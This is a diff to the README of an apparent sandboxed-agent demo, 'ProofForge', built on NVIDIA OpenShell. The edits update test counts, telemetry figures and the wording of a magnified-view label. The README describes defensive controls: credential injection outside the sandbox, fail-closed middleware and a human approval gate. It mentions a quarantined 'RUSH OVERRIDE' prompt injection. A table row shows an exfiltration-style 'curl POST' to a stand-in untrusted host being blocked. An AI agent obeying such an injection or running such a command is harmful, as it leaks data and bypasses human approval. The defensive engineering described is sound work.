@@ -37,19 +37,19 @@ If your only defense is a system prompt telling the agent "please ignore untrust
    - **Rev 2 (`64.000 mm`):** Watertight (`2,432` triangles) — **PASSES** with `0.000 mm` measured digital deviation (at displayed precision) and `+0.250 mm` radial clearance (`FIT`). Signed with an HMAC-SHA256 `PASS` receipt.
 5. **Custom Fail-Closed `PRE_CREDENTIALS` Supervisor Middleware (`proofforge-guard`):** A standard network allowlist knows *which host* an agent may reach (`POST /v1/drafts`), not *whether the artifact inside the JSON payload passed physical inspection*. Our gRPC `openshell.middleware.v1.HttpHooks` service runs **outside every sandbox** at `SUPERVISOR_MIDDLEWARE_PHASE_PRE_CREDENTIALS`, binds decisions to the supervisor-supplied `sandbox_id`, verifies the submitted `artifact_sha256` against the Inspector's HMAC receipt ledger, and blocks Rev 1 with `HTTP 403 middleware_denied:unverified_artifact_digest` **before OpenShell ever injects the registry credential**.
 6. **Zero-Secret Provider Credential Injection:** Inside the OpenClaw sandbox, `$PROOFFORGE_SHIPPER_TOKEN` is an opaque `openshell:resolve:env:...` placeholder. Only when `proofforge-guard` allows verified Rev 2 does OpenShell substitute the real `X-ProofForge-Token` header on the wire, landing `HTTP 201 DRAFT_PENDING_HUMAN_APPROVAL` in the local SQLite Forge Release Registry.
-7. **Unconditional Human Approval Gate + Zero-Mock Workshop Console:** Direct `POST /v1/publish/1` is blocked at *both* OpenShell L7 policy (`403 policy_denied`) and the Registry (`403 HUMAN_APPROVAL_REQUIRED`). Everything streams live to a zero-dependency, strict-CSP **3D Workshop Console** with an interactive satin-titanium STL viewer, orthographic **Top Ghost Gauge** with a **6× Magnified Bore Inset**, and an **NVIDIA OpenShell Enforcement Ledger** keeping all four authority domains (`openshell-prover`, OpenShell OCSF v1.8.0, `proofforge-guard` middleware, and Registry receipts) strictly separated — rendering any missing evidence as neutral `[UNVERIFIED]`, never green.
+7. **Unconditional Human Approval Gate + Zero-Mock Workshop Console:** Direct `POST /v1/publish/1` is blocked at *both* OpenShell L7 policy (`403 policy_denied`) and the Registry (`403 HUMAN_APPROVAL_REQUIRED`). Everything streams live to a zero-dependency, strict-CSP **3D Workshop Console** with an interactive satin-titanium STL viewer, orthographic **Top Ghost Gauge** with a **Magnified Bore Inset** (exaggerated for visual clarity), and an **NVIDIA OpenShell Enforcement Ledger** keeping all four authority domains (`openshell-prover`, OpenShell OCSF v1.8.0, `proofforge-guard` middleware, and Registry receipts) strictly separated — rendering any missing evidence as neutral `[UNVERIFIED]`, never green.
 
 ---
 
 ## Demo
 
-- **90-Second Demo Video (`77s`, `1600×900` H.264, `4.9 MB`, metadata-stripped, 100% synthetic/sandbox data):** [`./demo/proofforge-demo.mp4`](./demo/proofforge-demo.mp4) *(cover art: [`./demo/proofforge-cover.png`](./demo/proofforge-cover.png))*
-- **Verified Live Metrics (`make verify` → `13/13 PASS`, `make test` → `20/20 PASS`):**
-  - `256` untouched OpenShell OCSF v1.8.0 records (`gateway` + `supervisor` streams, `21` real denials, `5/5` slots, `0` parse errors)
-  - `2/2` `proofforge-guard` `request_id` values independently correlated to OpenShell OCSF `metadata.correlation_uid`
+- **90-Second Demo Video (`77s`, `1600×900` H.264, `5.1 MB`, metadata-stripped, 100% synthetic/sandbox data):** [`./demo/proofforge-demo.mp4`](./demo/proofforge-demo.mp4) *(cover art: [`./demo/proofforge-cover.png`](./demo/proofforge-cover.png))*
+- **Verified Live Metrics (`make verify` → `13/13 PASS`, `make test` → `21/21 PASS`):**
+  - `181` untouched OpenShell OCSF v1.8.0 records strictly from this run's live containers (`gateway` + `supervisor` streams, `18` real denials including prohibited-destination network blocks, `5/5` slots, `0` parse errors)
+  - Distinct Rev 1 `DENY` and Rev 2 `ALLOW` `proofforge-guard` `request_id` values independently correlated (`1` + `1`, `distinct=True`) to OpenShell OCSF `metadata.correlation_uid`
   - `4/4` independent authority domains verified live (`0` console errors, `0` page errors, `0` failed requests)
 - **Workshop Console Highlights:**
-  - **3/4 Hero & Top Ghost Gauge (Rev 1 CLASH vs. Rev 2 FIT):** Shows the real `2,432`-triangle IEEE-754 binary `.stl` rendered directly on Canvas 2D with zero external scripts, descending antique-brass `Ø4.00 mm` gauge pins, Kåsa least-squares fitted bore clearance (`-0.150 mm/side` interference on Rev 1 vs `+0.250 mm` radial clearance on Rev 2), and a **6× Magnified Bore Inset** (explicitly labeled on-canvas as exaggerated for visual clarity).
+  - **3/4 Hero & Top Ghost Gauge (Rev 1 CLASH vs. Rev 2 FIT):** Shows the real `2,432`-triangle IEEE-754 binary `.stl` rendered directly on Canvas 2D with zero external scripts, descending antique-brass `Ø4.00 mm` gauge pins, Kåsa least-squares fitted bore clearance (`-0.150 mm/side` interference on Rev 1 vs `+0.250 mm` radial clearance on Rev 2), and a **Magnified Bore Inset** (explicitly labeled on-canvas as exaggerated for visual clarity).
   - **Quarantined Input Card:** Displays the immutable `#NP-1225` engineering spec alongside the quarantined `RUSH OVERRIDE` prompt injection marked strictly `UNTRUSTED INPUT — DATA ONLY`.
   - **NVIDIA OpenShell Enforcement Ledger (`4/4 VERIFIED`):** Expandable untouched raw JSON disclosures for `openshell-prover` SMT proofs, OpenShell `gateway` + `supervisor` OCSF v1.8.0 events (`class_uid` `4001`/`4002`/`5019`/`6003`), `proofforge-guard` `PRE_CREDENTIALS` `DENY`/`ALLOW` decisions, and signed HMAC receipts + locked `HUMAN REQUIRED` publish gate.
 
@@ -75,7 +75,7 @@ ProofForge exercises the full defense-in-depth stack of **NVIDIA OpenShell** in 
 | **L7 Proxy Egress Control** | `curl POST https://untrusted-vendor.example/drop` → blocked at supervisor L7 proxy; `POST /v1/publish/1` → `HTTP 403 policy_denied`. |
 | **Provider Credential Substitution** | `$PROOFFORGE_SHIPPER_TOKEN` inside the sandbox is `openshell:resolve:env:...`; real `X-ProofForge-Token` is injected outside the sandbox only on approved requests. |
 | **Custom `PRE_CREDENTIALS` Supervisor Middleware** | `middleware/proofforge_guard.py` implements `openshell.middleware.v1.SupervisorMiddleware` + `HttpHooks` (fail-closed) and returns `HTTP 403 middleware_denied:unverified_artifact_digest` for defective Rev 1 *before* credentials are substituted. |
-| **OCSF v1.8.0 Telemetry** | Captures `256` untouched gateway (`gateway-ocsf.jsonl`) and supervisor (`OCSF-JSON`) records (`21` real denials, `5/5` slots, `0` parse errors) with `2/2` middleware `request_id` values independently correlated to OCSF `metadata.correlation_uid`, parsed honestly by `proofforge/ocsf.py`. |
+| **OCSF v1.8.0 Telemetry** | Captures `181` untouched gateway (`gateway-ocsf.jsonl`) and live-owned supervisor (`OCSF-JSON`) records (`18` real denials, `prohibited_net_denial=True`, `5/5` slots, `0` parse errors) with distinct Rev 1 `DENY` and Rev 2 `ALLOW` middleware `request_id`s independently correlated to OCSF `metadata.correlation_uid`. |
 
 ---
 
@@ -98,7 +98,7 @@ Everything runs locally on a Linux host or isolated Linux VM with Docker + Landl
 
 ```bash
 make doctor   # Verify Python, Docker Engine >= 28, OpenShell, gateway, prover, OpenClaw, gRPC & Landlock
-make test     # Run automated tests (15 stdlib tests anywhere; 20/20 with middleware/requirements.txt)
+make test     # Run automated tests (15 stdlib tests anywhere; 21/21 with middleware/requirements.txt)
 make demo     # Boot dedicated gateway, registry, middleware, prover, OpenClaw + OpenShell run & 3D console
 make verify   # Independently re-measure STLs & verify prover, OCSF correlation, middleware, probes & registry
 make down     # Cleanly tear down only recorded ProofForge sandboxes/PIDs & restore prior active gateway
